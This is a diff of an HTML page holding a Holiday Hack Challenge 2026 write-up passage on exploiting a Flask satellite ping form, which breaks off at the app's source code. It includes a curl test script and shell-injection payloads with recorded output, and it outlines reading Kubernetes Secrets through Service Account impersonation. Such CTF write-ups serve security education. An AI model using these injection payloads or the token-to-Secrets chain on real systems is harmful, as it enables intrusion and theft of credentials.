@@ -31,6 +31,8 @@
     
   
   
+    <meta name="description" content="A Flask command injection provides a foothold in a Kubernetes Pod. The decisive finding is not root access, but an RBAC impersonation permission that turns a limited Service Account into a Secrets reader.">
+  
   
     <meta name="keywords" content="HHC2026,">
   
@@ -49,9 +51,7 @@
   <meta property="og:url" content="http://localhost:1313/articles/kubernetes-introduction/">
 	<meta property="og:site_name" content="Holiday Hack Challenge 2026">
 	<meta property="og:title" content="Kubernetes Introduction">
-	<meta property="og:description" content="Objective # Difficulty Description 3/5 Morcel Nougat in Constellation Command found a door with a party behind it: a FrostLink satellite pinger. Find out who’s invited, and enter the secret you uncover in your badge. The door opens after five completed challenges and a full chat with Morcel. NPC mission statement # We’re in! Behold: the FrostLink Satellite Pinger. Pick a satellite, press ping, and it answers. Somebody’s been very busy up there!
-That ping box talks to its cluster in ways it probably shouldn’t. See what it lets you do, and what that leads to.
-Psst: you didn’t hear any of this from me.">
+	<meta property="og:description" content="From a satellite ping form to Kubernetes Service Account impersonation and Secret disclosure.">
 	<meta property="og:locale" content="en_us">
 	<meta property="og:type" content="article">
 		<meta property="article:section" content="articles">
@@ -62,9 +62,7 @@ Psst: you didn’t hear any of this from me.">
   
 	<meta name="twitter:card" content="summary">
 	<meta name="twitter:title" content="Kubernetes Introduction">
-	<meta name="twitter:description" content="Objective # Difficulty Description 3/5 Morcel Nougat in Constellation Command found a door with a party behind it: a FrostLink satellite pinger. Find out who’s invited, and enter the secret you uncover in your badge. The door opens after five completed challenges and a full chat with Morcel. NPC mission statement # We’re in! Behold: the FrostLink Satellite Pinger. Pick a satellite, press ping, and it answers. Somebody’s been very busy up there!
-That ping box talks to its cluster in ways it probably shouldn’t. See what it lets you do, and what that leads to.
-Psst: you didn’t hear any of this from me.">
+	<meta name="twitter:description" content="From a satellite ping form to Kubernetes Service Account impersonation and Secret disclosure.">
 
   
   
@@ -168,6 +166,16 @@ Psst: you didn’t hear any of this from me.">
 
   
   
+
+  
+  
+  
+  
+  <script
+    defer
+    type="text/javascript"
+    src="/js/mermaid.bundle.46b132e3a662f3d83161af5fa3dce5785effe58ef1ee04e8c4477519a61bbee200207c15029d5f89a98d1bb106e9bf2a9148f8b2d0d318c2a107f3fa63128ab4.js"
+    integrity="sha512-RrEy46Zi89gxYa9fo9zleF7/5Y7x7gToxEd1GaYbvuIAIHwVAp1fiamNG7EG6b8qkUj4stDTGMKhB/P6YxKKtA=="></script>
 
 
 
@@ -369,7 +377,7 @@ Psst: you didn’t hear any of this from me.">
     "articleSection": "Articles",
     "name": "Kubernetes Introduction",
     "headline": "Kubernetes Introduction",
-    
+    "description": "From a satellite ping form to Kubernetes Service Account impersonation and Secret disclosure.",
     "inLanguage": "en-us",
     "url" : "http://localhost:1313/articles/kubernetes-introduction/",
     "author" : {
@@ -385,7 +393,7 @@ Psst: you didn’t hear any of this from me.">
     "keywords": ["HHC2026"],
     
     "mainEntityOfPage": "http://localhost:1313/articles/kubernetes-introduction/",
-    "wordCount":  140 
+    "wordCount":  3223 
   }]
   </script>
 
@@ -700,7 +708,7 @@ Psst: you didn’t hear any of this from me.">
   <div class="flex flex-row flex-wrap items-center">
     
     
-      <time datetime="2026-12-01T15:11:02&#43;01:00">December 1, 2026</time><span class="px-2 text-primary-500">&middot;</span><span>140 words</span><span class="px-2 text-primary-500">&middot;</span><span title="Reading time">1 min</span>
+      <time datetime="2026-12-01T15:11:02&#43;01:00">December 1, 2026</time><span class="px-2 text-primary-500">&middot;</span><span>3223 words</span><span class="px-2 text-primary-500">&middot;</span><span title="Reading time">16 mins</span>
     
 
     
@@ -788,7 +796,6 @@ Psst: you didn’t hear any of this from me.">
     <li><a href="#solution">Solution</a>
       <ul>
         <li><a href="#initial-observations">Initial observations</a></li>
-        <li><a href="#investigation">Investigation</a></li>
         <li><a href="#final-result">Final result</a></li>
       </ul>
     </li>
@@ -811,7 +818,6 @@ Psst: you didn’t hear any of this from me.">
     <li><a href="#solution">Solution</a>
       <ul>
         <li><a href="#initial-observations">Initial observations</a></li>
-        <li><a href="#investigation">Investigation</a></li>
         <li><a href="#final-result">Final result</a></li>
       </ul>
     </li>
@@ -890,7 +896,22 @@ Psst: you didn’t hear any of this from me.">
     </span>
     
 </h2>
-<p>Describe the initial observations, investigation, commands, evidence, and solution in chronological order.</p>
+<p>This challenge starts with a satellite ping form, but the satellite addresses are mostly a distraction. The vulnerability is in how the application constructs a command. The real objective is to understand what that initial foothold can do <strong>inside Kubernetes</strong>.</p>
+<p>The investigation followed the evidence from an HTTP form to a shell, then from an unprivileged Pod to Kubernetes API authorization. The confirmed sequence is:</p>
+<pre class="not-prose mermaid">
+flowchart TD
+    A[HTTP POST: satellite parameter] --> B[Flask backend: shell=True]
+    B --> C[OS command injection: appuser, UID 1000]
+    C --> D[Mounted Kubernetes Service Account token]
+    D --> E[Authenticated Kubernetes API request]
+    E --> F[SelfSubjectRulesReview]
+    F --> G[RBAC: impersonate secrets-viewer]
+    G --> H[Impersonate-User header]
+    H --> I[List Secrets in default namespace]
+    I --> J[Secret: ctf-flag]
+    J --> K[Base64 decode: HHC flag]
+</pre>
+
 
 <h3 class="relative group">Initial observations
     <div id="initial-observations" class="anchor"></div>
@@ -902,15 +923,481 @@ Psst: you didn’t hear any of this from me.">
     
 </h3>
 
-<h3 class="relative group">Investigation
-    <div id="investigation" class="anchor"></div>
+<h4 class="relative group">The FrostLink Satellite Pinger
+    <div id="the-frostlink-satellite-pinger" class="anchor"></div>
     
     <span
         class="absolute top-0 w-6 transition-opacity opacity-0 -start-6 not-prose group-hover:opacity-100 select-none">
-        <a class="text-primary-300 dark:text-neutral-700 !no-underline" href="#investigation" aria-label="Anchor">#</a>
+        <a class="text-primary-300 dark:text-neutral-700 !no-underline" href="#the-frostlink-satellite-pinger" aria-label="Anchor">#</a>
     </span>
     
-</h3>
+</h4>
+<p>The application presents ten satellites in a dropdown. Each has a private IP address from the <code>10.42.x.x</code> range. Selecting a satellite and clicking <strong>Ping</strong> submits a form and displays a response below it.</p>
+<p><figure><img
+    class="my-0 rounded-md"
+    loading="lazy"
+    decoding="async"
+    fetchpriority="low"
+    alt="FrostLink Satellite Pinger with the satellite selector open"
+    src="/images/kubernetes-introduction-1.png"
+    ></figure>
+</p>
+<p><em>Figure 1 — The actual FrostLink Satellite Pinger interface captured during the investigation.</em></p>
+<p>The form is straightforward:</p>
+<div class="highlight-wrapper"><div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-html" data-lang="html"><span style="display:flex;"><span>&lt;<span style="color:#f92672">form</span> <span style="color:#a6e22e">method</span><span style="color:#f92672">=</span><span style="color:#e6db74">&#34;POST&#34;</span>&gt;
+</span></span><span style="display:flex;"><span>  &lt;<span style="color:#f92672">select</span> <span style="color:#a6e22e">name</span><span style="color:#f92672">=</span><span style="color:#e6db74">&#34;satellite&#34;</span> <span style="color:#a6e22e">id</span><span style="color:#f92672">=</span><span style="color:#e6db74">&#34;satellite-select&#34;</span> <span style="color:#a6e22e">required</span>&gt;
+</span></span><span style="display:flex;"><span>    &lt;<span style="color:#f92672">option</span> <span style="color:#a6e22e">value</span><span style="color:#f92672">=</span><span style="color:#e6db74">&#34;10.42.0.11&#34;</span>&gt;Yule-01 (10.42.0.11)&lt;/<span style="color:#f92672">option</span>&gt;
+</span></span><span style="display:flex;"><span>    <span style="color:#75715e">&lt;!-- Other satellite options omitted --&gt;</span>
+</span></span><span style="display:flex;"><span>  &lt;/<span style="color:#f92672">select</span>&gt;
+</span></span><span style="display:flex;"><span>  &lt;<span style="color:#f92672">button</span> <span style="color:#a6e22e">type</span><span style="color:#f92672">=</span><span style="color:#e6db74">&#34;submit&#34;</span>&gt;Ping&lt;/<span style="color:#f92672">button</span>&gt;
+</span></span><span style="display:flex;"><span>&lt;/<span style="color:#f92672">form</span>&gt;</span></span></code></pre></div></div>
+<p>I also found an HTML comment:</p>
+<div class="highlight-wrapper"><div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-html" data-lang="html"><span style="display:flex;"><span><span style="color:#75715e">&lt;!-- To ensure availability of the satellites, kubernetes has been
+</span></span></span><span style="display:flex;"><span><span style="color:#75715e">     deployed to loadbalance the requests to the satellites. --&gt;</span></span></span></code></pre></div></div>
+<p>That establishes Kubernetes as part of the scenario, but not yet a vulnerability. The IP addresses are consistent with a Kubernetes Pod network; at this stage, treating them as proof of a particular Kubernetes distribution would have been premature.</p>
+<p>The page loads <code>/static/js/app.js</code>. I examined that file before probing the backend. It parses the embedded satellite metadata, generates the stars and orbital animations, and lets a user select a satellite by clicking its icon. It does <strong>not</strong> submit a separate API call or implement a ping operation. The interesting attack surface is the server-side form handler, not the visual JavaScript.</p>
+<p>A captured request established the input:</p>
+<div class="highlight-wrapper"><div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-http" data-lang="http"><span style="display:flex;"><span><span style="color:#a6e22e">POST</span> /?id=&lt;session-id&gt;&amp;username=&lt;session-user&gt; <span style="color:#66d9ef">HTTP</span><span style="color:#f92672">/</span><span style="color:#ae81ff">1.1</span>
+</span></span><span style="display:flex;"><span>Content-Type<span style="color:#f92672">:</span> <span style="color:#ae81ff">application/x-www-form-urlencoded</span>
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>satellite=10.42.0.11</span></span></code></pre></div></div>
+<p>The application was reached at <code>https://kubechall-gaswrzlj4glnf.gx.holidayhackchallenge.com/</code> with challenge-session query parameters. I have deliberately left the actual session identifier and username out of the published examples. Supply the full URL from your own challenge session when reproducing the steps.</p>
+
+<h4 class="relative group">Building a repeatable test harness
+    <div id="building-a-repeatable-test-harness" class="anchor"></div>
+    
+    <span
+        class="absolute top-0 w-6 transition-opacity opacity-0 -start-6 not-prose group-hover:opacity-100 select-none">
+        <a class="text-primary-300 dark:text-neutral-700 !no-underline" href="#building-a-repeatable-test-harness" aria-label="Anchor">#</a>
+    </span>
+    
+</h4>
+<p>The dropdown offers a fixed set of addresses, but client-side selection is not a security boundary. To see what the server accepts, I used a minimal Bash wrapper named <code>test.sh</code>.</p>
+<div class="highlight-wrapper"><div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span><span style="color:#75715e">#!/usr/bin/env bash
+</span></span></span><span style="display:flex;"><span>set -u
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>: <span style="color:#e6db74">&#34;</span><span style="color:#e6db74">${</span>CHALLENGE_URL:?Set CHALLENGE_URL to the full challenge URL<span style="color:#e6db74">}</span><span style="color:#e6db74">&#34;</span>
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>test_target<span style="color:#f92672">()</span> <span style="color:#f92672">{</span>
+</span></span><span style="display:flex;"><span>    local target<span style="color:#f92672">=</span><span style="color:#e6db74">&#34;</span>$1<span style="color:#e6db74">&#34;</span>
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>    printf <span style="color:#e6db74">&#39;\n========================================\n&#39;</span>
+</span></span><span style="display:flex;"><span>    printf <span style="color:#e6db74">&#39;Target: %s\n&#39;</span> <span style="color:#e6db74">&#34;</span>$target<span style="color:#e6db74">&#34;</span>
+</span></span><span style="display:flex;"><span>    printf <span style="color:#e6db74">&#39;========================================\n&#39;</span>
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>    curl -sS --max-time <span style="color:#ae81ff">15</span> <span style="color:#ae81ff">\
+</span></span></span><span style="display:flex;"><span>        --data-urlencode <span style="color:#e6db74">&#34;satellite=</span>$target<span style="color:#e6db74">&#34;</span> <span style="color:#ae81ff">\
+</span></span></span><span style="display:flex;"><span>        <span style="color:#e6db74">&#34;</span>$CHALLENGE_URL<span style="color:#e6db74">&#34;</span> |
+</span></span><span style="display:flex;"><span>        sed -n <span style="color:#e6db74">&#39;/&lt;div class=&#34;output&#34;&gt;/,/&lt;\/div&gt;/p&#39;</span>
+</span></span><span style="display:flex;"><span><span style="color:#f92672">}</span>
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span><span style="color:#66d9ef">if</span> <span style="color:#f92672">((</span> $# &gt; <span style="color:#ae81ff">0</span> <span style="color:#f92672">))</span>; <span style="color:#66d9ef">then</span>
+</span></span><span style="display:flex;"><span>    test_target <span style="color:#e6db74">&#34;</span>$1<span style="color:#e6db74">&#34;</span>
+</span></span><span style="display:flex;"><span><span style="color:#66d9ef">else</span>
+</span></span><span style="display:flex;"><span>    targets<span style="color:#f92672">=(</span>
+</span></span><span style="display:flex;"><span>        <span style="color:#e6db74">&#39;10.42.0.11&#39;</span>
+</span></span><span style="display:flex;"><span>        <span style="color:#e6db74">&#39;10.42.0.12&#39;</span>
+</span></span><span style="display:flex;"><span>        <span style="color:#e6db74">&#39;10.42.4.52&#39;</span>
+</span></span><span style="display:flex;"><span>        <span style="color:#e6db74">&#39;127.0.0.1&#39;</span>
+</span></span><span style="display:flex;"><span>        <span style="color:#e6db74">&#39;localhost&#39;</span>
+</span></span><span style="display:flex;"><span>        <span style="color:#e6db74">&#39;invalid&#39;</span>
+</span></span><span style="display:flex;"><span>        <span style="color:#e6db74">&#39;kubernetes.default.svc&#39;</span>
+</span></span><span style="display:flex;"><span>        <span style="color:#e6db74">&#39;&#39;</span>
+</span></span><span style="display:flex;"><span>    <span style="color:#f92672">)</span>
+</span></span><span style="display:flex;"><span>    <span style="color:#66d9ef">for</span> target in <span style="color:#e6db74">&#34;</span><span style="color:#e6db74">${</span>targets[@]<span style="color:#e6db74">}</span><span style="color:#e6db74">&#34;</span>; <span style="color:#66d9ef">do</span>
+</span></span><span style="display:flex;"><span>        test_target <span style="color:#e6db74">&#34;</span>$target<span style="color:#e6db74">&#34;</span>
+</span></span><span style="display:flex;"><span>    <span style="color:#66d9ef">done</span>
+</span></span><span style="display:flex;"><span><span style="color:#66d9ef">fi</span></span></span></code></pre></div></div>
+<p>Usage:</p>
+<div class="highlight-wrapper"><div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>export CHALLENGE_URL<span style="color:#f92672">=</span><span style="color:#e6db74">&#39;https://kubechall-gaswrzlj4glnf.gx.holidayhackchallenge.com/?id=YOUR_SESSION_ID&amp;username=YOUR_USERNAME&#39;</span>
+</span></span><span style="display:flex;"><span>chmod +x test.sh
+</span></span><span style="display:flex;"><span>./test.sh
+</span></span><span style="display:flex;"><span>./test.sh <span style="color:#e6db74">&#39;localhost&#39;</span></span></span></code></pre></div></div>
+<p>This is a cleaned-up, reproducible version of the script used during the investigation. The <code>--data-urlencode</code> option matters because our later payloads contain shell metacharacters. The HTML extraction is deliberately simple: it prints the <code>output</code> element, but some application errors may fall outside that element. It does not convert HTML entities back to their original characters.</p>
+
+<h4 class="relative group">1. Establishing the baseline
+    <div id="1-establishing-the-baseline" class="anchor"></div>
+    
+    <span
+        class="absolute top-0 w-6 transition-opacity opacity-0 -start-6 not-prose group-hover:opacity-100 select-none">
+        <a class="text-primary-300 dark:text-neutral-700 !no-underline" href="#1-establishing-the-baseline" aria-label="Anchor">#</a>
+    </span>
+    
+</h4>
+<p>I started with normal satellite entries, loopback addresses and invalid hostnames. The results were revealing:</p>
+<table>
+	<thead>
+			<tr>
+					<th>Input</th>
+					<th>Observed response</th>
+					<th>Interpretation</th>
+			</tr>
+	</thead>
+	<tbody>
+			<tr>
+					<td><code>10.42.0.11</code></td>
+					<td><code>PING 127.0.0.1</code></td>
+					<td>Selected address is substituted before pinging.</td>
+			</tr>
+			<tr>
+					<td><code>10.42.0.12</code></td>
+					<td><code>PING 127.0.0.1</code></td>
+					<td>The behaviour is not specific to one satellite.</td>
+			</tr>
+			<tr>
+					<td><code>10.42.4.52</code></td>
+					<td><code>PING 127.0.0.1</code></td>
+					<td>Substitution also affects another satellite group.</td>
+			</tr>
+			<tr>
+					<td><code>127.0.0.1</code></td>
+					<td>Four successful replies</td>
+					<td>A value absent from the dropdown is accepted.</td>
+			</tr>
+			<tr>
+					<td><code>localhost</code></td>
+					<td><code>PING localhost (::1)</code></td>
+					<td>A hostname is accepted and resolved to IPv6 loopback.</td>
+			</tr>
+			<tr>
+					<td><code>invalid</code></td>
+					<td><code>ping: invalid: Name or service not known</code></td>
+					<td>The application discloses the underlying utility&rsquo;s error.</td>
+			</tr>
+			<tr>
+					<td><code>kubernetes.default.svc</code></td>
+					<td><code>Error: Command timed out</code></td>
+					<td>The command hit a server-side timeout; this alone does not establish DNS resolution or API connectivity.</td>
+			</tr>
+			<tr>
+					<td>Empty value</td>
+					<td>No visible output</td>
+					<td>The backend does not attempt the command for empty input.</td>
+			</tr>
+	</tbody>
+</table>
+<p>The table is a comparison, but the actual responses show why the baseline mattered. The original satellite IP was not pinged:</p>
+<div class="highlight-wrapper"><div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>Target: 10.42.0.11
+</span></span><span style="display:flex;"><span>&lt;div class=&#34;output&#34;&gt;PING 127.0.0.1 (127.0.0.1) 56(84) bytes of data.
+</span></span><span style="display:flex;"><span>64 bytes from 127.0.0.1: icmp_seq=1 ttl=64 time=0.021 ms
+</span></span><span style="display:flex;"><span>64 bytes from 127.0.0.1: icmp_seq=2 ttl=64 time=0.037 ms
+</span></span><span style="display:flex;"><span>64 bytes from 127.0.0.1: icmp_seq=3 ttl=64 time=0.035 ms
+</span></span><span style="display:flex;"><span>64 bytes from 127.0.0.1: icmp_seq=4 ttl=64 time=0.036 ms
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>--- 127.0.0.1 ping statistics ---
+</span></span><span style="display:flex;"><span>4 packets transmitted, 4 received, 0% packet loss, time 3062ms
+</span></span><span style="display:flex;"><span>rtt min/avg/max/mdev = 0.021/0.032/0.037/0.006 ms
+</span></span><span style="display:flex;"><span>&lt;/div&gt;</span></span></code></pre></div></div>
+<p>An input that was not in the dropdown reached the underlying <code>ping</code> program and exposed its error:</p>
+<div class="highlight-wrapper"><div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>Target: invalid
+</span></span><span style="display:flex;"><span>&lt;div class=&#34;output&#34;&gt;ping: invalid: Name or service not known
+</span></span><span style="display:flex;"><span>&lt;/div&gt;</span></span></code></pre></div></div>
+<p>Two observations changed the investigation. First, the ten satellite values were <strong>not</strong> enforced as an allowlist. Second, the backend returned recognisable Linux <code>ping</code> output. That suggested a command-line program and gave us a hypothesis to test: user-supplied text might be inserted into a shell command.</p>
+
+<h4 class="relative group">2. Determining whether the input reaches a shell
+    <div id="2-determining-whether-the-input-reaches-a-shell" class="anchor"></div>
+    
+    <span
+        class="absolute top-0 w-6 transition-opacity opacity-0 -start-6 not-prose group-hover:opacity-100 select-none">
+        <a class="text-primary-300 dark:text-neutral-700 !no-underline" href="#2-determining-whether-the-input-reaches-a-shell" aria-label="Anchor">#</a>
+    </span>
+    
+</h4>
+<p>I tested whitespace, quotes and shell metacharacters rather than immediately attempting a complex payload:</p>
+<div class="highlight-wrapper"><div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>./test.sh <span style="color:#e6db74">&#39;localhost localhost&#39;</span>
+</span></span><span style="display:flex;"><span>./test.sh <span style="color:#e6db74">&#39;&#34;localhost&#34;&#39;</span>
+</span></span><span style="display:flex;"><span>./test.sh <span style="color:#e6db74">&#34;&#39;localhost&#39;&#34;</span>
+</span></span><span style="display:flex;"><span>./test.sh <span style="color:#e6db74">&#39;localhost;&#39;</span>
+</span></span><span style="display:flex;"><span>./test.sh <span style="color:#e6db74">&#39;localhost|&#39;</span>
+</span></span><span style="display:flex;"><span>./test.sh <span style="color:#e6db74">&#39;localhost&amp;&#39;</span></span></span></code></pre></div></div>
+<p>The <code>localhost localhost</code> payload produced <code>ping</code>&rsquo;s own usage text, indicating that whitespace could create extra command-line arguments. Quoted <code>localhost</code> still resolved successfully. Those findings suggested shell interpretation but did not yet prove execution of an <em>additional</em> command.</p>
+<p>The first decisive distinction came from an unfinished pipeline. Here is the recorded response, retaining the HTML wrapper printed by <code>test.sh</code>:</p>
+<div class="highlight-wrapper"><div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>$ ./test.sh &#39;localhost|&#39;
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>========================================
+</span></span><span style="display:flex;"><span>Target: localhost|
+</span></span><span style="display:flex;"><span>========================================
+</span></span><span style="display:flex;"><span>        &lt;div class=&#34;output&#34;&gt;/bin/sh: 1: Syntax error: end of file unexpected
+</span></span><span style="display:flex;"><span>&lt;/div&gt;</span></span></code></pre></div></div>
+<p>That error comes from <code>/bin/sh</code>, not from <code>ping</code>. The pipe character was interpreted as shell syntax. A normal DNS lookup failure would instead look like the <code>invalid</code> test above.</p>
+<p>I then submitted an explicit second command, using <code>echo</code> only to print a distinctive marker:</p>
+<div class="highlight-wrapper"><div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>./test.sh <span style="color:#e6db74">&#39;localhost; echo HHC2026_POC&#39;</span></span></span></code></pre></div></div>
+<p>This was the <strong>actual response</strong> recorded during the challenge, including the four ICMP replies and the injected output:</p>
+<div class="highlight-wrapper"><div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>========================================
+</span></span><span style="display:flex;"><span>Target: localhost; echo HHC2026_POC
+</span></span><span style="display:flex;"><span>========================================
+</span></span><span style="display:flex;"><span>        &lt;div class=&#34;output&#34;&gt;PING localhost (::1) 56 data bytes
+</span></span><span style="display:flex;"><span>64 bytes from localhost (::1): icmp_seq=1 ttl=64 time=0.018 ms
+</span></span><span style="display:flex;"><span>64 bytes from localhost (::1): icmp_seq=2 ttl=64 time=0.031 ms
+</span></span><span style="display:flex;"><span>64 bytes from localhost (::1): icmp_seq=3 ttl=64 time=0.038 ms
+</span></span><span style="display:flex;"><span>64 bytes from localhost (::1): icmp_seq=4 ttl=64 time=0.035 ms
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>--- localhost ping statistics ---
+</span></span><span style="display:flex;"><span>4 packets transmitted, 4 received, 0% packet loss, time 3059ms
+</span></span><span style="display:flex;"><span>rtt min/avg/max/mdev = 0.018/0.030/0.038/0.007 ms
+</span></span><span style="display:flex;"><span>HHC2026_POC
+</span></span><span style="display:flex;"><span>&lt;/div&gt;</span></span></code></pre></div></div>
+<p>The order matters. <code>ping</code> completed normally, then <code>HHC2026_POC</code> appeared on a separate line. This is direct evidence that the shell executed the injected <code>echo</code> and that its stdout was returned in the HTTP response. We therefore had <strong>in-band OS command injection (CWE-78)</strong>, not simply a way to manipulate <code>ping</code> arguments.</p>
+<p>The two tests prove different things: <code>localhost|</code> revealed a shell parser, while <code>localhost; echo HHC2026_POC</code> proved arbitrary additional command execution and output disclosure.</p>
+
+<h4 class="relative group">3. Identifying the process and its environment
+    <div id="3-identifying-the-process-and-its-environment" class="anchor"></div>
+    
+    <span
+        class="absolute top-0 w-6 transition-opacity opacity-0 -start-6 not-prose group-hover:opacity-100 select-none">
+        <a class="text-primary-300 dark:text-neutral-700 !no-underline" href="#3-identifying-the-process-and-its-environment" aria-label="Anchor">#</a>
+    </span>
+    
+</h4>
+<p>With command execution confirmed, the next question was what we had actually compromised. I ran a few read-only commands:</p>
+<div class="highlight-wrapper"><div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>./test.sh <span style="color:#e6db74">&#39;localhost; id&#39;</span>
+</span></span><span style="display:flex;"><span>./test.sh <span style="color:#e6db74">&#39;localhost; hostname&#39;</span>
+</span></span><span style="display:flex;"><span>./test.sh <span style="color:#e6db74">&#39;localhost; pwd&#39;</span>
+</span></span><span style="display:flex;"><span>./test.sh <span style="color:#e6db74">&#39;localhost; uname -a&#39;</span>
+</span></span><span style="display:flex;"><span>./test.sh <span style="color:#e6db74">&#39;localhost; command -v kubectl&#39;</span>
+</span></span><span style="display:flex;"><span>./test.sh <span style="color:#e6db74">&#39;localhost; command -v curl&#39;</span></span></span></code></pre></div></div>
+<p>Key results:</p>
+<div class="highlight-wrapper"><div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>uid=1000(appuser) gid=1000(appuser) groups=1000(appuser)
+</span></span><span style="display:flex;"><span>webapp-5656c899c5-7v9k7
+</span></span><span style="display:flex;"><span>/app
+</span></span><span style="display:flex;"><span>Linux webapp-5656c899c5-7v9k7 6.1.0-49-cloud-amd64 ... x86_64 GNU/Linux
+</span></span><span style="display:flex;"><span># kubectl: no path returned
+</span></span><span style="display:flex;"><span>/usr/bin/curl</span></span></code></pre></div></div>
+<p>For example, the <code>id</code> response preserved both the normal ping output and the result of the injected command:</p>
+<div class="highlight-wrapper"><div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>$ ./test.sh &#39;localhost; id&#39;
+</span></span><span style="display:flex;"><span>...
+</span></span><span style="display:flex;"><span>--- localhost ping statistics ---
+</span></span><span style="display:flex;"><span>4 packets transmitted, 4 received, 0% packet loss, time 3070ms
+</span></span><span style="display:flex;"><span>rtt min/avg/max/mdev = 0.020/0.034/0.041/0.008 ms
+</span></span><span style="display:flex;"><span>uid=1000(appuser) gid=1000(appuser) groups=1000(appuser)
+</span></span><span style="display:flex;"><span>&lt;/div&gt;</span></span></code></pre></div></div>
+<p><code>...</code> above denotes omitted ICMP lines; the UID/GID line is reproduced exactly from the recorded response.</p>
+<p>We were executing as <strong>UID 1000</strong>, not root. The hostname follows the usual naming pattern of a Pod created by a Deployment. That was consistent with the Kubernetes hint, but still did not describe our API permissions.</p>
+<p>This distinction is central to the challenge. Linux user privileges and Kubernetes API privileges are separate security boundaries. A process can be unprivileged inside its container while its Service Account holds permissions that matter at the cluster level.</p>
+<p>I then examined the application directory:</p>
+<div class="highlight-wrapper"><div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>./test.sh <span style="color:#e6db74">&#39;localhost; ls -la /app&#39;</span>
+</span></span><span style="display:flex;"><span>./test.sh <span style="color:#e6db74">&#39;localhost; ls -la /app/templates&#39;</span>
+</span></span><span style="display:flex;"><span>./test.sh <span style="color:#e6db74">&#39;localhost; ls -la /app/static&#39;</span>
+</span></span><span style="display:flex;"><span>./test.sh <span style="color:#e6db74">&#39;localhost; cat /app/app.py&#39;</span>
+</span></span><span style="display:flex;"><span>./test.sh <span style="color:#e6db74">&#39;localhost; cat /app/requirements.txt&#39;</span></span></span></code></pre></div></div>
+<p>The files were readable by <code>appuser</code>. The requirements were <code>Flask==3.0.0</code> and <code>Werkzeug==3.0.1</code>. The application source gave us something more valuable than another payload: <strong>the root cause</strong>.</p>
+
+<h4 class="relative group">4. Verifying the vulnerability in the actual source
+    <div id="4-verifying-the-vulnerability-in-the-actual-source" class="anchor"></div>
+    
+    <span
+        class="absolute top-0 w-6 transition-opacity opacity-0 -start-6 not-prose group-hover:opacity-100 select-none">
+        <a class="text-primary-300 dark:text-neutral-700 !no-underline" href="#4-verifying-the-vulnerability-in-the-actual-source" aria-label="Anchor">#</a>
+    </span>
+    
+</h4>
+<p>The relevant <code>/app/app.py</code> code reads the form value, rewrites known satellite addresses and then passes the resulting text to a shell:</p>
+<div class="highlight-wrapper"><div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-python" data-lang="python"><span style="display:flex;"><span>host <span style="color:#f92672">=</span> request<span style="color:#f92672">.</span>form<span style="color:#f92672">.</span>get(<span style="color:#e6db74">&#39;satellite&#39;</span>, <span style="color:#e6db74">&#39;&#39;</span>)
+</span></span><span style="display:flex;"><span>selected_satellite <span style="color:#f92672">=</span> host
